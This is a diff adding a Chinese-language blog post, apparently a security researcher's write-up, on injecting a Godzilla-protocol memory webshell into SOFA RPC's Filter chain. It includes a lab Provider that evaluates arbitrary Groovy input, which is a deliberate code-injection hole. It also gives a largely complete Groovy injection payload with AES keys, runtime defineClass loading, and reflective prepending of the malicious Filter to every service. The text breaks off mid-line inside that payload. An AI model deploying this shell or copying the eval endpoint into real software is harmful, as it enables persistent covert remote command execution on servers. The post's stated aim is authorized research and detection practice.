@@ -1,0 +1,546 @@
+<!DOCTYPE html>
+<html lang="zn-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=2">
+<meta name="theme-color" content="#222">
+<meta name="generator" content="Hexo 6.3.0">
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
+  <link rel="mask-icon" href="/images/logo.svg" color="#222">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+<link rel="stylesheet" href="/lib/font-awesome/css/all.min.css">
+
+<script id="hexo-configurations">
+    var NexT = window.NexT || {};
+    var CONFIG = {"hostname":"example.com","root":"/","scheme":"Muse","version":"7.8.0","exturl":false,"sidebar":{"position":"left","display":"always","padding":18,"offset":12,"onmobile":false},"copycode":{"enable":false,"show_result":false,"style":null},"back2top":{"enable":true,"sidebar":false,"scrollpercent":false},"bookmark":{"enable":false,"color":"#222","save":"auto"},"fancybox":false,"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"algolia":{"hits":{"per_page":10},"labels":{"input_placeholder":"Search for Posts","hits_empty":"We didn't find any results for the search: ${query}","hits_stats":"${hits} results found in ${time} ms"}},"localsearch":{"enable":false,"trigger":"auto","top_n_per_article":1,"unescape":false,"preload":false},"motion":{"enable":true,"async":false,"transition":{"post_block":"fadeIn","post_header":"slideDownIn","post_body":"slideDownIn","coll_header":"slideLeftIn","sidebar":"slideUpIn"}}};
+  </script>
+
+  <meta name="description" content="本文基于一套 SOFABoot + SOFA RPC 的授权实验环境，完整记录 SOFA RPC 框架内存马（Memory Shell）的原理、注入链路、实现代码与注意点">
+<meta property="og:type" content="article">
+<meta property="og:title" content="SOFA-RPC内存马">
+<meta property="og:url" content="http://example.com/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/index.html">
+<meta property="og:site_name" content="Zad&#39;s blog">
+<meta property="og:description" content="本文基于一套 SOFABoot + SOFA RPC 的授权实验环境，完整记录 SOFA RPC 框架内存马（Memory Shell）的原理、注入链路、实现代码与注意点">
+<meta property="og:locale" content="zn_CN">
+<meta property="og:image" content="http://example.com/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/image-20261225142041177.png">
+<meta property="article:published_time" content="2026-12-25T06:29:49.000Z">
+<meta property="article:modified_time" content="2026-12-25T06:35:55.972Z">
+<meta property="article:author" content="zad">
+<meta property="article:tag" content="内存马">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/image-20261225142041177.png">
+
+<link rel="canonical" href="http://example.com/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/">
+
+
+<script id="page-configurations">
+  // https://hexo.io/docs/variables.html
+  CONFIG.page = {
+    sidebar: "",
+    isHome : false,
+    isPost : true,
+    lang   : 'zn-CN'
+  };
+</script>
+
+  <title>SOFA-RPC内存马 | Zad's blog</title>
+  
+
+
+
+
+
+
+  <noscript>
+  <style>
+  .use-motion .brand,
+  .use-motion .menu-item,
+  .sidebar-inner,
+  .use-motion .post-block,
+  .use-motion .pagination,
+  .use-motion .comments,
+  .use-motion .post-header,
+  .use-motion .post-body,
+  .use-motion .collection-header { opacity: initial; }
+
+  .use-motion .site-title,
+  .use-motion .site-subtitle {
+    opacity: initial;
+    top: initial;
+  }
+
+  .use-motion .logo-line-before i { left: initial; }
+  .use-motion .logo-line-after i { right: initial; }
+  </style>
+</noscript>
+
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="container use-motion">
+    <div class="headband"></div>
+
+    <header class="header" itemscope itemtype="http://schema.org/WPHeader">
+      <div class="header-inner"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="Toggle navigation bar">
+      <span class="toggle-line toggle-line-first"></span>
+      <span class="toggle-line toggle-line-middle"></span>
+      <span class="toggle-line toggle-line-last"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <span class="logo-line-before"><i></i></span>
+      <h1 class="site-title">Zad's blog</h1>
+      <span class="logo-line-after"><i></i></span>
+    </a>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger">
+    </div>
+  </div>
+</div>
+
+
+
+
+<nav class="site-nav">
+  <ul id="menu" class="main-menu menu">
+        <li class="menu-item menu-item-home">
+
+    <a href="/" rel="section"><i class="fa fa-home fa-fw"></i>Home</a>
+
+  </li>
+        <li class="menu-item menu-item-archives">
+
+    <a href="/archives/" rel="section"><i class="fa fa-archive fa-fw"></i>Archives</a>
+
+  </li>
+  </ul>
+</nav>
+
+
+
+
+</div>
+    </header>
+
+    
+  <div class="back-to-top">
+    <i class="fa fa-arrow-up"></i>
+    <span>0%</span>
+  </div>
+
+
+    <main class="main">
+      <div class="main-inner">
+        <div class="content-wrap">
+          
+
+          <div class="content post posts-expand">
+            
+
+    
+  
+  
+  <article itemscope itemtype="http://schema.org/Article" class="post-block" lang="zn-CN">
+    <link itemprop="mainEntityOfPage" href="http://example.com/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/images/touxiang.jpeg">
+      <meta itemprop="name" content="zad">
+      <meta itemprop="description" content="不忘初心,方得始终">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Zad's blog">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          SOFA-RPC内存马
+        </h1>
+
+        <div class="post-meta">
+            <span class="post-meta-item">
+              <span class="post-meta-item-icon">
+                <i class="far fa-calendar"></i>
+              </span>
+              <span class="post-meta-item-text">Posted on</span>
+              
+
+              <time title="Created: 2026-12-25 14:29:49 / Modified: 14:35:55" itemprop="dateCreated datePublished" datetime="2026-12-25T14:29:49+08:00">2026-12-25</time>
+            </span>
+
+          
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody">
+
+      
+        <h1 id="SOFA-RPC-内存马"><a href="#SOFA-RPC-内存马" class="headerlink" title="SOFA RPC 内存马"></a>SOFA RPC 内存马</h1><blockquote>
+<p>本文基于一套 SOFABoot + SOFA RPC 的授权实验环境，完整记录 SOFA RPC 框架内存马（Memory Shell）的原理、注入链路、实现代码与注意点。仅供安全研究、授权渗透测试以及防守方检测&#x2F;溯源演练使用，请勿用于未授权目标。</p>
+</blockquote>
+<h2 id="目录"><a href="#目录" class="headerlink" title="目录"></a>目录</h2><ol>
+<li><a href="#%E4%B8%80%E6%A1%86%E6%9E%B6%E4%BB%8B%E7%BB%8D">框架介绍</a></li>
+<li><a href="#%E4%BA%8C%E5%86%85%E5%AD%98%E9%A9%AC%E6%B3%A8%E5%85%A5%E7%BB%86%E8%8A%82">内存马注入细节</a></li>
+<li><a href="#%E4%B8%89%E5%85%B7%E4%BD%93%E5%AE%9E%E7%8E%B0%E4%BB%A3%E7%A0%81">具体实现代码</a></li>
+<li><a href="#%E5%9B%9B%E9%9C%80%E8%A6%81%E6%B3%A8%E6%84%8F%E7%9A%84%E7%82%B9">需要注意的点</a></li>
+</ol>
+<hr>
+<h2 id="一、框架介绍"><a href="#一、框架介绍" class="headerlink" title="一、框架介绍"></a>一、框架介绍</h2><h3 id="1-1-SOFABoot-与-SOFA-RPC"><a href="#1-1-SOFABoot-与-SOFA-RPC" class="headerlink" title="1.1 SOFABoot 与 SOFA RPC"></a>1.1 SOFABoot 与 SOFA RPC</h3><p><strong>SOFABoot</strong> 是蚂蚁集团开源的、基于 Spring Boot 的增强框架，核心能力包括：</p>
+<ul>
+<li><code>@SofaService</code> &#x2F; <code>@SofaReference</code>：应用内&#x2F;跨应用的 RPC 服务发布与引用注解；</li>
+<li>模块化（isle）：Spring 上下文隔离，多模块开发；</li>
+<li>健康检查（healthcheck）：Readiness Check 等；</li>
+<li>日志空间隔离（log-sofa-boot-starter）。</li>
+</ul>
+<p><strong>SOFA RPC</strong> 是其中的 RPC 框架，主要特点：</p>
+<ul>
+<li>默认 <strong>Bolt</strong> 协议：基于 Netty 的长连接二进制协议，支持心跳、握手；</li>
+<li>多序列化：默认 hessian；</li>
+<li><strong>Filter 扩展机制</strong>：通过 <code>META-INF/services/sofa-rpc/com.alipay.sofa.rpc.filter.Filter</code> 与 <code>@Extension</code>、<code>@AutoActive</code> 注册拦截器；</li>
+<li><code>ExtensionLoader</code>：SPI 式扩展点加载。</li>
+</ul>
+<p>本文实验版本：<code>sofaboot-dependencies 3.19.1</code>，对应 <code>sofa-rpc-all 5.8.3</code>。</p>
+<h3 id="1-2-关键组件与调用链"><a href="#1-2-关键组件与调用链" class="headerlink" title="1.2 关键组件与调用链"></a>1.2 关键组件与调用链</h3><p>一次 Provider 侧 RPC 调用的链路大致如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">BoltServerProcessor.handleRequest</span><br><span class="line">  └─&gt; doInvoke(serviceKey, Invoker, SofaRequest)</span><br><span class="line">        └─&gt; ProviderProxyInvoker.invoke(request)   // 持有 filterChain</span><br><span class="line">              └─&gt; FilterChain.invoke(request)</span><br><span class="line">                    └─&gt; invokerChain.invoke(request)  // FilterInvoker 链表</span><br><span class="line">                          └─&gt; ... 逐个 Filter ...</span><br><span class="line">                                └─&gt; ProviderInvoker.invoke(request)  // 真正反射调用业务实现</span><br></pre></td></tr></table></figure>
+
+<p>其中 <strong>Filter 链</strong> 是内存马的核心注入点，数据结构如下：</p>
+<ul>
+<li><code>FilterChain.invokerChain</code>：链头，类型 <code>FilterInvoker</code>；</li>
+<li><code>FilterInvoker</code>：<ul>
+<li><code>nextFilter</code>：当前节点包装的 <code>Filter</code>；</li>
+<li><code>invoker</code>：指向下一个 <code>FilterInvoker</code> 节点；</li>
+</ul>
+</li>
+<li>终端节点 <code>ProviderInvoker extends FilterInvoker</code>，覆写 <code>invoke</code> 真正执行业务方法。</li>
+</ul>
+<p><code>FilterInvoker.invoke(request)</code> 的语义（简化）：</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">public</span> SofaResponse <span class="title function_">invoke</span><span class="params">(SofaRequest request)</span> &#123;</span><br><span class="line">    <span class="keyword">if</span> (nextFilter != <span class="literal">null</span>) &#123;</span><br><span class="line">        <span class="keyword">return</span> nextFilter.invoke(invoker, request); <span class="comment">// 把&quot;下一个节点&quot;作为 invoker 传给 Filter</span></span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">return</span> invoker.invoke(request); <span class="comment">// 终端：继续向下</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>Filter.invoke(FilterInvoker invoker, SofaRequest request)</code> 中，Filter 若要继续走后续链，就调用 <code>invoker.invoke(request)</code>；若<strong>直接返回自己的 <code>SofaResponse</code> 而不调用 <code>invoker.invoke</code><strong>，则实现了</strong>短路拦截</strong>——这就是内存马”先于业务执行并回显”的原理。</p>
+<h3 id="1-3-实验环境拓扑"><a href="#1-3-实验环境拓扑" class="headerlink" title="1.3 实验环境拓扑"></a>1.3 实验环境拓扑</h3><p>本实验是”攻防对照”式的双进程结构：</p>
+<table>
+<thead>
+<tr>
+<th>进程</th>
+<th>端口</th>
+<th>角色</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Consumer</td>
+<td>18080</td>
+<td>HTTP 入口（Spring Boot + Tomcat）</td>
+<td>暴露 <code>POST /rpc/eval</code>，把 <code>code</code> 参数经 RPC 转发给 Provider</td>
+</tr>
+<tr>
+<td>Provider</td>
+<td>12200</td>
+<td>RPC 服务端（<code>web-application-type=none</code>）</td>
+<td>真正执行 Groovy 表达式，无 Web 容器</td>
+</tr>
+</tbody></table>
+<p>关键接口与实现：</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// rpc-api 模块，Consumer 与 Provider 共享</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">interface</span> <span class="title class_">GroovyRpcService</span> &#123;</span><br><span class="line">    String <span class="title function_">eval</span><span class="params">(String code)</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// Provider 端：真正的 Groovy 表达式注入点</span></span><br><span class="line"><span class="meta">@Service</span></span><br><span class="line"><span class="meta">@SofaService(bindings = &#123;@SofaServiceBinding(bindingType = &quot;bolt&quot;)&#125;)</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">GroovyRpcServiceImpl</span> <span class="keyword">implements</span> <span class="title class_">GroovyRpcService</span> &#123;</span><br><span class="line">    <span class="meta">@Override</span></span><br><span class="line">    <span class="keyword">public</span> String <span class="title function_">eval</span><span class="params">(String code)</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> String.valueOf(<span class="keyword">new</span> <span class="title class_">GroovyShell</span>().evaluate(code));</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// Consumer 端：8080 入口，本身不执行 Groovy，只转发</span></span><br><span class="line"><span class="meta">@RestController</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">RpcEvalController</span> &#123;</span><br><span class="line">    <span class="meta">@SofaReference(binding = @SofaReferenceBinding(bindingType = &quot;bolt&quot;, directUrl = &quot;bolt://...:12200&quot;))</span></span><br><span class="line">    <span class="keyword">private</span> GroovyRpcService groovyRpcService;</span><br><span class="line"></span><br><span class="line">    <span class="meta">@PostMapping(&quot;/rpc/eval&quot;)</span></span><br><span class="line">    <span class="keyword">public</span> String <span class="title function_">eval</span><span class="params">(<span class="meta">@RequestParam(&quot;code&quot;)</span> String code, HttpServletRequest request)</span> &#123;</span><br><span class="line">        <span class="keyword">return</span> groovyRpcService.eval(code);   <span class="comment">// 转发到 Provider</span></span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h2 id="二、内存马注入细节"><a href="#二、内存马注入细节" class="headerlink" title="二、内存马注入细节"></a>二、内存马注入细节</h2><h3 id="2-1-SOFA-RPC-Filter-链的运行时注入点"><a href="#2-1-SOFA-RPC-Filter-链的运行时注入点" class="headerlink" title="2.1 SOFA RPC Filter 链的运行时注入点"></a>2.1 SOFA RPC Filter 链的运行时注入点</h3><p>目标是：把一段恶意逻辑以 <code>Filter</code> 的形式，运行时前插到已发布服务的 Filter 链头。</p>
+<p><strong>定位路径</strong>（全部反射）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">ServerFactory.getServers()</span><br><span class="line">  └─&gt; BoltServer.invokerMap              // Map&lt;String, Invoker&gt;，按端口复用</span><br><span class="line">        └─&gt; ProviderProxyInvoker.filterChain   // 每个已导出服务一个 FilterChain</span><br><span class="line">              └─&gt; FilterChain.invokerChain     // FilterInvoker 链表头</span><br></pre></td></tr></table></figure>
+
+<p><strong>前插算法</strong>：</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">FilterInvoker</span> <span class="variable">oldHead</span> <span class="operator">=</span> (FilterInvoker) readField(filterChain, <span class="string">&quot;invokerChain&quot;</span>);</span><br><span class="line"><span class="type">FilterInvoker</span> <span class="variable">wrapped</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FilterInvoker</span>(maliciousFilter, oldHead, oldHead.getConfig());</span><br><span class="line">writeField(filterChain, <span class="string">&quot;invokerChain&quot;</span>, wrapped);</span><br></pre></td></tr></table></figure>
+
+<p><code>FilterInvoker</code> 有公开构造 <code>FilterInvoker(Filter, FilterInvoker, AbstractInterfaceConfig)</code>，<code>getConfig()</code> 也是公开的，因此前插一个节点只需要反射读写 <code>invokerChain</code> 这一个字段，不需要修改 <code>META-INF/services</code>，也不需要重启。</p>
+<p>前插后，恶意 Filter 处于链的最前端：它先看到每个 <code>SofaRequest</code>，可以<strong>短路返回</strong>（不调用 <code>invoker.invoke</code>）实现回显，也可以放行。</p>
+<h3 id="2-2-哥斯拉协议内存马"><a href="#2-2-哥斯拉协议内存马" class="headerlink" title="2.2 哥斯拉协议内存马"></a>2.2 哥斯拉协议内存马</h3><p>在 Filter 形态之上，可以承载任意协议。本文实现的是<strong>哥斯拉（Godzilla）JAVA_AES_BASE64 协议</strong>，目的是让标准哥斯拉客户端能够通过 <code>/rpc/eval</code> 完成连接与命令执行。</p>
+<p><strong>加密协议</strong>（来自哥斯拉官方 jar 反编译确认）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">AES 密钥 xc = MD5(密钥)[0:16]              // 小写十六进制</span><br><span class="line">响应标记 md5 = MD5(密码 + xc)               // 大写十六进制</span><br><span class="line">HTTP 参数名    = 密码                       // 哥斯拉把&quot;密码&quot;当作参数名</span><br><span class="line">加密算法      = AES/ECB/PKCS5Padding</span><br><span class="line">请求体        = base64( AES( gzip(命令) ) )</span><br></pre></td></tr></table></figure>
+
+<p><strong>两阶段执行</strong>（与哥斯拉 JSP 模板一致）：</p>
+<ol>
+<li><strong>阶段 1</strong>：客户端发送 payload 类的字节码（AES 加密）。Shell 解密后 <code>defineClass</code> 加载，<strong>返回空响应</strong>。</li>
+<li><strong>阶段 2</strong>：客户端发送 gzip 压缩后的命令（序列化的 key-value map）。Shell 解密后实例化 payload，按约定调用：<ul>
+<li><code>payload.equals(ByteArrayOutputStream)</code> —— 设置输出流；</li>
+<li><code>payload.equals(byte[])</code> —— 把解密后的命令字节写入 <code>requestData</code>；</li>
+<li><code>payload.toString()</code> —— 执行，结果经 gzip 写入输出流。</li>
+</ul>
+</li>
+</ol>
+<p><strong>响应格式</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">md5[0:16] + base64( AES( gzip(执行结果) ) ) + md5[16:32]</span><br></pre></td></tr></table></figure>
+
+<p><strong>命令序列化格式</strong>（gzip 之前的原始字节，<code>key + 0x02 + int32le(len) + value</code> 重复）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">methodName \x02 \x04\x00\x00\x00 test</span><br></pre></td></tr></table></figure>
+
+<p>其中长度采用<strong>小端</strong> 4 字节整数，分隔符为 <code>0x02</code>。</p>
+<p><strong>回显通道</strong>：恶意 Filter 的返回值就是 <code>SofaResponse.appResponse</code>（一个 ASCII 字符串），它经 Bolt RPC 原路返回到 Consumer，再由 <code>RpcEvalController</code> 写进 HTTP 响应体。这正是”只访问 18080 也能回显”的关键——<strong>回显走的是 RPC 返回值通道，而非 Web Servlet 通道</strong>。</p>
+<hr>
+<h2 id="三、具体实现代码"><a href="#三、具体实现代码" class="headerlink" title="三、具体实现代码"></a>三、具体实现代码</h2><h3 id="3-1-自包含-Groovy-注入载荷（最终版）"><a href="#3-1-自包含-Groovy-注入载荷（最终版）" class="headerlink" title="3.1 自包含 Groovy 注入载荷（最终版）"></a>3.1 自包含 Groovy 注入载荷（最终版）</h3><p>以下是完整、可直接用于 <code>/rpc/eval</code> 的注入脚本。它做了三件事：</p>
+<ol>
+<li>定义一个实现哥斯拉协议的匿名 <code>Filter</code>；</li>
+<li>反射定位 Provider 上所有已发布服务的 <code>FilterChain</code>；</li>
+<li>把恶意 Filter 前插到每个 Filter 链头。</li>
+</ol>
+<figure class="highlight groovy"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> com.alipay.sofa.rpc.filter.Filter</span><br><span class="line"><span class="keyword">import</span> com.alipay.sofa.rpc.filter.FilterInvoker</span><br><span class="line"><span class="keyword">import</span> com.alipay.sofa.rpc.core.request.SofaRequest</span><br><span class="line"><span class="keyword">import</span> com.alipay.sofa.rpc.core.response.SofaResponse</span><br><span class="line"><span class="keyword">import</span> com.alipay.sofa.rpc.server.ServerFactory</span><br><span class="line"><span class="keyword">import</span> javax.crypto.Cipher</span><br><span class="line"><span class="keyword">import</span> javax.crypto.spec.SecretKeySpec</span><br><span class="line"><span class="keyword">import</span> java.lang.reflect.Field</span><br><span class="line"><span class="keyword">import</span> java.util.Base64</span><br><span class="line"></span><br><span class="line"><span class="comment">// 凭据派生（密码=code，密钥=key）</span></span><br><span class="line"><span class="keyword">def</span> XC  = <span class="string">&#x27;3c6e0b8a9c15224a&#x27;</span>                  <span class="comment">// MD5(&quot;key&quot;)[0:16]</span></span><br><span class="line"><span class="keyword">def</span> MD5 = <span class="string">&#x27;494E882A955B92DEEB257D6994A2ACAC&#x27;</span>  <span class="comment">// MD5(&quot;code&quot;+XC) 大写</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> aes = &#123; <span class="type">byte</span>[] data, <span class="type">boolean</span> encrypt -&gt;</span><br><span class="line">    <span class="keyword">def</span> c = Cipher.getInstance(<span class="string">&#x27;AES&#x27;</span>)</span><br><span class="line">    c.init(encrypt ? Cipher.ENCRYPT_MODE : Cipher.DECRYPT_MODE,</span><br><span class="line">           <span class="keyword">new</span> SecretKeySpec(XC.getBytes(<span class="string">&#x27;UTF-8&#x27;</span>), <span class="string">&#x27;AES&#x27;</span>))</span><br><span class="line">    c.doFinal(data)</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 恶意 Filter：拦截 eval(code)，实现哥斯拉两阶段协议</span></span><br><span class="line"><span class="keyword">def</span> shell = <span class="keyword">new</span> Filter() &#123;</span><br><span class="line">    Class payload = <span class="literal">null</span></span><br><span class="line"></span><br><span class="line">    SofaResponse invoke(FilterInvoker invoker, SofaRequest request) &#123;</span><br><span class="line">        <span class="keyword">def</span> args = request.getMethodArgs()</span><br><span class="line">        <span class="keyword">if</span> (args != <span class="literal">null</span> &amp;&amp; args.length &gt; <span class="number">0</span> &amp;&amp; args[<span class="number">0</span>] <span class="keyword">instanceof</span> String) &#123;</span><br><span class="line">            String code = args[<span class="number">0</span>]</span><br><span class="line">            <span class="keyword">try</span> &#123;</span><br><span class="line">                <span class="type">byte</span>[] data = Base64.decoder.decode(code)</span><br><span class="line">                <span class="type">byte</span>[] decrypted = aes(data, <span class="literal">false</span>)</span><br><span class="line">                <span class="keyword">if</span> (decrypted != <span class="literal">null</span>) &#123;</span><br><span class="line">                    SofaResponse resp = <span class="keyword">new</span> SofaResponse()</span><br><span class="line">                    <span class="comment">// 阶段1（payload 类字节码，约 34KB）或首次：加载并返回空</span></span><br><span class="line">                    <span class="keyword">if</span> (payload == <span class="literal">null</span> || decrypted.length &gt; <span class="number">10000</span>) &#123;</span><br><span class="line">                        <span class="keyword">def</span> freshLoader = <span class="keyword">new</span> ClassLoader(Thread.currentThread().contextClassLoader) &#123;</span><br><span class="line">                            Class define(<span class="type">byte</span>[] b) &#123; <span class="keyword">return</span> defineClass(<span class="literal">null</span>, b, <span class="number">0</span>, b.length) &#125;</span><br><span class="line">                        &#125;</span><br><span class="line">                        payload = freshLoader.define(decrypted)</span><br><span class="line">                        resp.setAppResponse(<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">                    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                        <span class="comment">// 阶段2：执行命令</span></span><br><span class="line">                        <span class="keyword">def</span> out = <span class="keyword">new</span> ByteArrayOutputStream()</span><br><span class="line">                        Object f = payload.newInstance()</span><br><span class="line">                        f.equals(out)</span><br><span class="line">                        f.equals(decrypted)</span><br><span class="line">                        f.toString()</span><br><span class="line">                        <span class="type">byte</span>[] result = out.toByteArray()</span><br><span class="line">                        resp.setAppResponse(MD5.substring(<span class="number">0</span>, <span class="number">16</span>)</span><br><span class="line">                            + Base64.encoder.encodeToString(aes(result, <span class="literal">true</span>))</span><br><span class="line">                            + MD5.substring(<span class="number">16</span>))</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">return</span> resp</span><br><span class="line">                &#125;</span><br><span class="line">            &#125; <span class="keyword">catch</span> (Throwable t) &#123;</span><br><span class="line">                <span class="comment">// 非哥斯拉请求：落到 Groovy 正常求值</span></span><br><span class="line">            &#125;</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> invoker.invoke(request)</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 反射工具：沿继承链找字段</span></span><br><span class="line"><span class="keyword">def</span> readField = &#123; obj, name -&gt;</span><br><span class="line">    Class c = obj.getClass()</span><br><span class="line">    <span class="keyword">while</span> (c != <span class="literal">null</span>) &#123;</span><br><span class="line">        <span class="keyword">try</span> &#123;</span><br><span class="line">            Field f = c.getDeclaredField(name)</span><br><span class="line">            f.setAccessible(<span class="literal">true</span>)</span><br><span class="line">            <span class="keyword">return</span> f.get(obj)</span><br><span class="line">        &#125; <span class="keyword">catch</span> (NoSuchFieldException e) &#123; c = c.getSuperclass() &#125;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">null</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 注入：ServerFactory -&gt; BoltServer.invokerMap -&gt; ProviderProxyInvoker.filterChain -&gt; invokerChain</span></span><br><span class="line"><span class="type">int</span> injected = <span class="number">0</span></span><br><span class="line"><span class="keyword">for</span> (s <span class="keyword">in</span> ServerFactory.getServers()) &#123;</span><br><span class="line">    <span class="keyword">def</span> invokerMap = readField(s, <span class="string">&#x27;invokerMap&#x27;</span>)</span><br><span class="line">    <span class="keyword">if</span> (invokerMap == <span class="literal">null</span>) &#123; <span class="keyword">continue</span> &#125;</span><br><span class="line">    <span class="keyword">for</span> (inv <span class="keyword">in</span> invokerMap.values()) &#123;</span><br><span class="line">        <span class="keyword">if</span> (inv == <span class="literal">null</span>) &#123; <span class="keyword">continue</span> &#125;</span><br><span class="line">        <span class="keyword">def</span> filterChain = readField(inv, <span 